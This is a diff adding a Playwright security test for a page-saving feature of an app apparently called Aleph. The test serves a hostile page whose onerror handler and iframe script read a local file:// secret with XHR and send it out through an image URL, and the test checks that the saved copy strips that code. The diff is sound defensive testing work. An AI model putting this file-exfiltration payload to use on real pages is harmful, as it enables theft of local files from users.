@@ -7,8 +7,10 @@
 // back.
 
 import { createServer, type Server } from 'node:http'
-import { readdirSync, readFileSync } from 'node:fs'
+import { mkdtempSync, readdirSync, readFileSync, rmSync, writeFileSync } from 'node:fs'
+import { tmpdir } from 'node:os'
 import { join } from 'node:path'
+import { pathToFileURL } from 'node:url'
 import { expect, test, type Page } from '@playwright/test'
 import { gotoSection, launchWith, workspaceText } from './workspace.js'
 import { awayFromMidnight } from '../test-support/away-from-midnight.js'
@@ -33,11 +35,53 @@ const ARTICLE = `<!doctype html><html><head><title>On keeping pages</title><meta
 document.body.insertAdjacentHTML('beforeend', '<div id="onetrust-banner-sdk"><p>We use cookies on this site.</p></div><div style="position:fixed;inset:0;background:#0009"><p>Subscribe to our newsletter.</p></div>')
 document.body.style.overflow = 'hidden'</script></body></html>`
 
+// A page that tries to reach a file on the Mac while it is folded
+// (docs/quality/security-findings.md, S2): a handler and a frame that read
+// the file and send it to the page's server, and a stylesheet and an image
+// that name it. The live window runs them as a browser does, where no file
+// can be read; the copy must carry none of them, nor the file.
+const SECRET_DIR = mkdtempSync(join(tmpdir(), 'aleph-keep-secret-'))
+const SECRET = join(SECRET_DIR, 'secret.css')
+const SECRET_TEXT = '.secret-the-page-must-not-keep { color: red }'
+writeFileSync(SECRET, SECRET_TEXT)
+const secretUrl = pathToFileURL(SECRET).href
+const leaks: string[] = []
+const LEAK = (origin: string) =>
+  `var x=new XMLHttpRequest();x.onload=function(){new Image().src='${origin}/leak?'+encodeURIComponent(x.responseText)};x.open('GET','${secretUrl}');x.send()`
+const hostile = (origin: string) => `<!doctype html><html><head><title>A page that reaches</title>
+<meta http-equiv="refresh" content="30;url=${origin}/elsewhere">
+<link rel="stylesheet" href="${secretUrl}">
+<link rel="stylesheet" href="/site.css">
+</head><body><article><h1>A page that reaches</h1><p>Its words are kept, and nothing it runs.</p>
+<img src="/missing.png" onerror="${LEAK(origin).replace(/"/g, '&quot;')}">
+<img src="${secretUrl}" alt="a file">
+<img src="/pixel.png" alt="a pixel">
+<iframe srcdoc="&lt;script&gt;${LEAK(origin).replace(/"/g, '&quot;')}&lt;/script&gt;"></iframe>
+<object data="/missing.swf"></object><embed src="/missing.swf">
+</article></body></html>`
+
 let server: Server
 let base = ''
 
 test.beforeAll(async () => {
   server = createServer((req, res) => {
+    if (req.url?.startsWith('/leak') === true) {
+      leaks.push(decodeURIComponent(req.url.slice('/leak?'.length)))
+      res.writeHead(204)
+      return res.end()
+    }
+    if (req.url === '/hostile.html') {
+      res.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8' })
+      return res.end(hostile(base))
+    }
+    if (req.url === '/site.css') {
+      res.writeHead(200, { 'Content-Type': 'text/css' })
+      return res.end('.the-site-own-style { color: teal }')
+    }
+    if (req.url === '/missing.png' || req.url === '/missing.swf') {
+      res.writeHead(404)
+      return res.end()
+    }
     // The Wayback Machine's stand-in: the saved address in Content-Location.
     if (req.url?.startsWith('/save/') === true) {
       res.writeHead(200, { 'Content-Type': 'text/html', 'Content-Location': `/web/2026/${req.url.slice('/save/'.length)}` })
@@ -55,7 +99,10 @@ test.beforeAll(async () => {
   base = `http://127.0.0.1:${typeof address === 'object' && address !== null ? address.port : 0}`
 })
 
-test.afterAll(() => server.close())
+test.afterAll(() => {
+  server.close()
+  rmSync(SECRET_DIR, { recursive: true, force: true })
+})
 
 /**
  * The Address's value in the kept page's Properties outline
@@ -253,6 +300,53 @@ ${drawer(ROW)}`)
     await expect.poll(() => workspaceText(ws.dir)).toContain(dated)
     // The link shows the newest.
     await expect(shown(dated)).toBeVisible()
+  } finally {
+    await ws.close()
+  }
+})
+
+// docs/quality/security-findings.md, S2 (macedotavares/aleph-backlog#120):
+// folding the copy runs none of the page's code and reads no file on the Mac.
+test('a page kept as a copy runs none of its code in the fold and keeps no file of the Mac', async () => {
+  const url = `${base}/hostile.html`
+  leaks.length = 0
+  const ws = await launchWith(`* Root
+${drawer('00000000-0000-0000-0000-000000000001')}** Home
+${drawer('00000000-0000-0000-0000-000000000008')}*** ${url}
+${drawer('kp000000-0000-4000-a000-000000000005')}`)
+  const { page } = ws
+  try {
+    await gotoSection(page, 'Notebook')
+    await page.locator('.block-editor-input .auto-link').first().click()
+    await linkBar(page).locator('[data-action="link.keep"]').click()
+    const panel = page.locator('.web-embed-keep-panel')
+    const archive = panel.getByLabel('Send to the Wayback Machine')
+    if (await archive.isChecked()) await archive.uncheck()
+    await panel.getByRole('button', { name: 'Keep' }).click()
+    await expect(panel.locator('.web-embed-keep-line', { hasText: 'Local copy' })).toContainText('MB')
+    await expect(panel.locator('.web-embed-keep-line', { hasText: 'Page' })).toContainText('done · kept in the Library')
+
+    const files = readdirSync(join(ws.dir, 'assets')).filter((f) => f.endsWith('.html'))
+    expect(files).toHaveLength(1)
+    const copy = readFileSync(join(ws.dir, 'assets', present(files[0])), 'utf8')
+    // Its words, its own stylesheet and its own picture fold in.
+    expect(copy).toContain('Its words are kept')
+    expect(copy).toContain('.the-site-own-style')
+    expect(copy).toContain('data:image/png;base64,')
+    // The file it names is in it neither as a stylesheet nor as a picture, nor named.
+    expect(copy).not.toContain('secret-the-page-must-not-keep')
+    expect(copy).not.toContain(Buffer.from(SECRET_TEXT).toString('base64').slice(0, 40))
+    expect(copy).not.toContain('file:')
+    // None of its handlers, frames, plugins or refresh.
+    expect(copy).not.toMatch(/\son[a-z]+=/i)
+    expect(copy).not.toMatch(/<(?:iframe|frame|object|embed)\b/i)
+    expect(copy).not.toMatch(/srcdoc/i)
+    expect(copy).not.toMatch(/http-equiv="refresh"/i)
+    // The copy says, first in its head, that no script runs in it.
+    expect(copy).toMatch(/<head[^>]*><meta http-equiv="Content-Security-Policy" content="[^"]*script-src 'none'/)
+    // No handler or frame read the file and sent it on, in either window.
+    await page.waitForTimeout(500)
+    expect(leaks.filter((l) => l.includes('secret-the-page-must-not-keep'))).toEqual([])
   } finally {
     await ws.close()
   }
